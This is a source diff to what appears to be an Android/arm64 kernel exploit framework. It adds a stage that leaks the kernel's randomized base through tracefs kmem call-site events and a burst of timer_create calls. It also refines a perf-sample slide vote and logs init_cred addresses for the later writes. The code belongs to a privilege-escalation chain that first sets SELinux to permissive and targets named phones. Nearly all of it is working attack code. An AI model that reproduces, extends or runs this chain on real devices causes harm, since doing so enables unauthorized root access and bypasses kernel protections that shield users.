@@ -35,6 +35,7 @@
 #include "support/fatal_error.hpp"
 #include "support/native_resource.hpp"
 #include "support/run_state.hpp"
+#include "support/trace_slide.h"
 #include "vrko/vrko_tag.h"
 
 #include <fcntl.h>
@@ -50,6 +51,7 @@
 #include <atomic>
 #include <climits>
 #include <cstdint>
+#include <limits>
 #include <cstdio>
 #include <cstdlib>
 #include <cstring>
@@ -57,6 +59,7 @@
 #include <string>
 #include <string_view>
 #include <utility>
+#include <vector>
 
 namespace ghostlock::session::backend {
     namespace {
@@ -691,7 +694,7 @@ namespace ghostlock::session::backend {
          * vote from every sample; a shifted one does not. */
         bool umh_derive_slide(const profile::UmhFacts &umh,
                               const attack::PerfProbe &probe, uintptr_t link_base,
-                              uintptr_t *slide_out) {
+                              uintptr_t phys_low21, uintptr_t *slide_out) {
             if (probe.ip_count <= 0) {
                 pr_warning("umh stage: no perf IP samples\n");
                 return false;
@@ -761,12 +764,20 @@ namespace ghostlock::session::backend {
                      * BELOW the true base against each higher sibling; those
                      * cross-votes outnumbered the self-votes and both sampled
                      * OnePlus boots voted 2 MB low. 64 KiB sits far above
-                     * these entry functions and far below any cross-pair. */
+                     * these entry functions and far below any cross-pair.
+                     *
+                     * `phys_low21` is the physical misalignment folded into
+                     * arm64 x23 (`slide & 0x1fffff`): the runtime IP includes
+                     * it, so a true sample's residual is
+                     * `phys_low21 + offset_within_function`. Account for it
+                     * when a trace slide is known; with 0 the old rule holds. */
                     const uint64_t delta = ip - offsets[static_cast<size_t>(j)];
                     const uintptr_t base =
                             static_cast<uintptr_t>(delta) &
                             ~static_cast<uintptr_t>(0x1fffffU);
-                    if (delta - static_cast<uint64_t>(base) >= 0x10000ULL) {
+                    const uint64_t residual = delta - static_cast<uint64_t>(base);
+                    if (residual < static_cast<uint64_t>(phys_low21) ||
+                        residual - static_cast<uint64_t>(phys_low21) >= 0x10000ULL) {
                         continue;
                     }
                     add(base);
@@ -835,6 +846,18 @@ namespace ghostlock::session::backend {
                 const char *v = getenv("GHOSTLOCK_LAB_UMH_INSERT_ONLY");
                 return v != nullptr && v[0] == '1';
             }();
+            /* Lab lever (QEMU TCG host, 2026-12-21): TCG runs the 500k-getpid
+             * perf probe in slightly over the product's 2 s comm wait (100 x
+             * 20 ms). GHOSTLOCK_LAB_COMM_WAIT_ITERS=<n> widens only that wait,
+             * so the full product comm/pty path can complete in the guest.
+             * Never set by the product; the route timing window is unchanged. */
+            const int32_t comm_wait_iters = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_COMM_WAIT_ITERS");
+                const int n = v != nullptr ? atoi(v) : 0;
+                return n > 100 && n <= 3000 ? n : 100;
+            }();
+            if (comm_wait_iters != 100)
+                pr_info("lab: comm wait iters=%d\n", comm_wait_iters);
 
             /* Carrier-node selection runs right after W1 (SELinux permissive)
              * and before any pty/perf/page/route state, so an interactive
@@ -932,7 +955,8 @@ namespace ghostlock::session::backend {
             if (!lab_insert_only) {
                 ta = std::thread(comm_body, &comm_a, "/system/bin/sh", &probe_a);
                 for (int32_t i = 0;
-                     i < 100 && comm_a.done.load(std::memory_order_acquire) == 0;
+                     i < comm_wait_iters &&
+                     comm_a.done.load(std::memory_order_acquire) == 0;
                      i++) {
                     usleep(20000);
                 }
@@ -945,7 +969,7 @@ namespace ghostlock::session::backend {
                 }
                 tb = std::thread(comm_body, &comm_b, "-c", nullptr);
                 tc = std::thread(comm_body, &comm_c, dot, nullptr);
-                for (int32_t i = 0; i < 100; i++) {
+                for (int32_t i = 0; i < comm_wait_iters; i++) {
                     if (comm_b.done.load(std::memory_order_acquire) != 0 &&
                         comm_c.done.load(std::memory_order_acquire) != 0) {
                         break;
@@ -961,10 +985,32 @@ namespace ghostlock::session::backend {
             }
 
             uintptr_t slide = 0;
-            if (!lab_insert_only &&
-                !umh_derive_slide(umh, probe_a, link_base, &slide)) {
-                stop_threads();
-                return StageResult::Failed;
+            if (!lab_insert_only) {
+                if (session.addresses.has_runtime_slide()) {
+                    /* The pre-W1 trace leak recovered the full x23 (including
+                     * the low-21 physical misalignment the perf vote masks
+                     * away). Keep the perf probe's vote as a 2 MB-page
+                     * cross-check when samples are available; the probe
+                     * itself still finds the comm tasks above. */
+                    slide = session.addresses.runtime_text_slide();
+                    uintptr_t perf_slide = 0;
+                    if (umh_derive_slide(
+                                umh, probe_a, link_base,
+                                slide & static_cast<uintptr_t>(0x1fffffU),
+                                &perf_slide) &&
+                        (perf_slide & static_cast<uintptr_t>(~0x1fffffU)) !=
+                                (slide & static_cast<uintptr_t>(~0x1fffffU))) {
+                        pr_warning("umh stage: trace slide 0x%zx disagrees with "
+                                   "the perf vote 0x%zx\n",
+                                   static_cast<size_t>(slide),
+                                   static_cast<size_t>(perf_slide));
+                        stop_threads();
+                        return StageResult::Failed;
+                    }
+                } else if (!umh_derive_slide(umh, probe_a, link_base, 0, &slide)) {
+                    stop_threads();
+                    return StageResult::Failed;
+                }
             }
             uintptr_t text_base = link_base + slide;
             /* Lab lever (2026-12-04): on this 6.6.66 image the perf vote lands
@@ -2404,6 +2450,177 @@ namespace ghostlock::session::backend {
             }
             return StageResult::Continue;
         }
+
+        /* Stage: recover the boot's runtime slide from the tracefs kmem
+         * call_site oracle before any image-relative write
+         * (docs/analysis/phys-slide-oracle-plan.md). Pure tracefs: no route,
+         * no heap, no anchor; profiles without `slide_leak` are untouched. */
+        StageResult trace_slide_stage(ExploitSession &session) {
+            const profile::TargetProfile &profile = session.profile;
+            if (!profile.has_slide_leak()) return StageResult::Continue;
+            if (session.addresses.has_runtime_slide()) return StageResult::Continue;
+            const auto leak = profile.slide_leak();
+            if (!leak.has_value() ||
+                leak->kind != profile::UmhLeakKind::KmemTimerCreate) {
+                pr_error("trace slide: unsupported leak kind; refusing before W1\n");
+                return StageResult::Failed;
+            }
+            if (leak->offset == 0 || (leak->offset & 3) != 0) {
+                pr_error("trace slide: invalid static site offset 0x%llx\n",
+                         static_cast<unsigned long long>(leak->offset));
+                return StageResult::Failed;
+            }
+            const profile::UmhFacts &umh = profile.umh();
+            if (!umh.text_base_delta.has_value()) {
+                pr_error("trace slide: profile has no umh.text_base_delta\n");
+                return StageResult::Failed;
+            }
+            const uintptr_t kimage = kernel::KIMAGE_TEXT_BASE;
+            const uintptr_t link_base = static_cast<uintptr_t>(
+                    static_cast<int64_t>(kimage) + *umh.text_base_delta);
+            if (leak->offset >
+                std::numeric_limits<uintptr_t>::max() - link_base) {
+                pr_error("trace slide: static site overflows\n");
+                return StageResult::Failed;
+            }
+            const uintptr_t static_site =
+                    link_base + static_cast<uintptr_t>(leak->offset);
+
+            if (trace_slide_tracing_on(0) != 0) {
+                pr_warning("trace slide: tracing_on=0 failed errno=%d\n", errno);
+                return StageResult::Failed;
+            }
+            int buffer_rc = 0;
+            const unsigned long kb =
+                    trace_slide_prepare_buffer(TRACE_SLIDE_DEFAULT_KB, &buffer_rc);
+            if (kb < 1024) {
+                pr_warning("trace slide: buffer_size_kb not expanded (write=%s "
+                           "readback=%lu)\n",
+                           buffer_rc != 0 ? "failed" : "ok", kb);
+            }
+            if (trace_slide_clear() != 0) {
+                pr_warning("trace slide: trace clear failed errno=%d\n", errno);
+            }
+            constexpr const char *kEnableEvent =
+                    "enable_event:kmem:kmem_cache_alloc\n";
+            constexpr const char *kDisableEvent =
+                    "disable_event:kmem:kmem_cache_alloc\n";
+            if (trace_slide_enable_event(kEnableEvent) != 0) {
+                pr_warning("trace slide: kmem event enable failed errno=%d\n",
+                           errno);
+                return StageResult::Failed;
+            }
+            /* The enable_event trigger clears the target's soft-disable bit
+             * only when its own rss_stat event fires.  timer_create() only
+             * allocates kernel slab objects, so an idle process may generate
+             * no rss_stat event at all; fault a small anonymous mapping while
+             * tracing is on, then discard the priming records. */
+            if (trace_slide_tracing_on(1) != 0) {
+                pr_warning("trace slide: tracing_on=1 (prime) failed errno=%d\n",
+                           errno);
+                (void) trace_slide_disable_event(kDisableEvent);
+                return StageResult::Failed;
+            }
+            if (trace_slide_prime_event() != 0) {
+                pr_warning("trace slide: rss_stat prime failed errno=%d\n",
+                           errno);
+                (void) trace_slide_tracing_on(0);
+                (void) trace_slide_disable_event(kDisableEvent);
+                return StageResult::Failed;
+            }
+            if (trace_slide_tracing_on(0) != 0) {
+                pr_warning("trace slide: tracing_on=0 (prime) failed errno=%d\n",
+                           errno);
+            }
+            if (trace_slide_clear() != 0) {
+                pr_warning("trace slide: trace clear after prime failed errno=%d\n",
+                           errno);
+            }
+            const int d0 = sched_getcpu();
+            trace_slide_drain_cpu(d0);
+            if (trace_slide_tracing_on(1) != 0) {
+                pr_warning("trace slide: tracing_on=1 failed errno=%d\n", errno);
+                (void) trace_slide_disable_event(kDisableEvent);
+                return StageResult::Failed;
+            }
+            constexpr int kBurst = 512;
+            const int made = trace_slide_timer_burst(kBurst);
+            usleep(3000);
+            const int d1 = sched_getcpu();
+            if (trace_slide_tracing_on(0) != 0) {
+                pr_warning("trace slide: tracing_on=0 (stop) failed errno=%d\n",
+                           errno);
+            }
+            constexpr size_t kRawCap = 32u << 20;
+            constexpr size_t kFirstCap = 24u << 20;
+            std::vector<unsigned char> raw(kRawCap);
+            long n = trace_slide_read_cpu(d0, raw.data(), kFirstCap);
+            if (n < 0) n = 0;
+            if (d1 != d0 && static_cast<size_t>(n) < kRawCap) {
+                const long n2 = trace_slide_read_cpu(
+                        d1, raw.data() + static_cast<size_t>(n),
+                        kRawCap - static_cast<size_t>(n));
+                if (n2 > 0) n += n2;
+            }
+            (void) trace_slide_disable_event(kDisableEvent);
+            if (n <= 0) {
+                pr_warning("trace slide: trace empty (made=%d d0=%d d1=%d)\n",
+                           made, d0, d1);
+                return StageResult::Failed;
+            }
+            struct timer_slide_bucket buckets[TIMER_SLIDE_MAX_BUCKETS] = {};
+            int nb = 0, overflow = 0;
+            (void) trace_slide_scan_sites(
+                    raw.data(), static_cast<size_t>(n),
+                    static_cast<int>(getpid()),
+                    static_cast<uint64_t>(static_site), nullptr, 0, 1,
+                    buckets, TIMER_SLIDE_MAX_BUCKETS, &nb, &overflow);
+            unsigned long long slide = 0;
+            int win = 0, second = 0;
+            const enum timer_slide_result picked = timer_slide_pick_allow_zero(
+                    static_cast<uint64_t>(static_site), made, buckets, nb,
+                    overflow, &slide, &win, &second);
+            if (picked != TIMER_SLIDE_OK) {
+                pr_warning("trace slide: vote failed reason=%s buckets=%d "
+                           "made=%d\n",
+                           timer_slide_result_name(picked), nb, made);
+                for (int k = 0; k < nb; k++) {
+                    pr_warning("trace slide: bucket[%d] site=0x%llx count=%d\n",
+                               k,
+                               static_cast<unsigned long long>(buckets[k].site),
+                               buckets[k].count);
+                }
+                return StageResult::Failed;
+            }
+            if (slide > std::numeric_limits<uint64_t>::max() -
+                                 static_cast<uint64_t>(static_site)) {
+                pr_warning("trace slide: winning site overflows\n");
+                return StageResult::Failed;
+            }
+            const uint64_t site = static_cast<uint64_t>(static_site) + slide;
+            uint64_t text_slide = 0, phys_slide = 0;
+            if (trace_slide_compute(
+                        site, static_cast<uint64_t>(link_base), leak->offset,
+                        session.addresses.phys_load(), &text_slide,
+                        &phys_slide) != 0) {
+                pr_warning("trace slide: computed slide fails the invariant "
+                           "site=0x%llx\n",
+                           static_cast<unsigned long long>(site));
+                return StageResult::Failed;
+            }
+            session.addresses.set_runtime_slide(phys_slide, text_slide);
+            pr_info("trace slide: kind=kmem_timer_create site=0x%llx count=%d "
+                    "slide=0x%llx phys=0x%llx\n",
+                    static_cast<unsigned long long>(site), win,
+                    static_cast<unsigned long long>(text_slide),
+                    static_cast<unsigned long long>(phys_slide));
+            pr_info("trace slide: committed init_cred image=0x%016zx "
+                    "alias=0x%016zx\n",
+                    static_cast<size_t>(session.addresses.init_cred_image_addr()),
+                    static_cast<size_t>(session.addresses.data_alias(
+                            session.addresses.init_cred_image_addr())));
+            return StageResult::Continue;
+        }
     } // namespace
 
     /* Stage: process setup and profile installation. */
@@ -2683,6 +2900,14 @@ namespace ghostlock::session::backend {
                                          const char *debug_dir,
                                          VictimChain &chain) {
         switch (run_setup(session, decoded, debug_dir)) {
+            case StageResult::Failed:
+                return StageResult::Failed;
+            case StageResult::Done:
+                return StageResult::Done;
+            case StageResult::Continue:
+                break;
+        }
+        switch (trace_slide_stage(session)) {
             case StageResult::Failed:
                 return StageResult::Failed;
             case StageResult::Done:
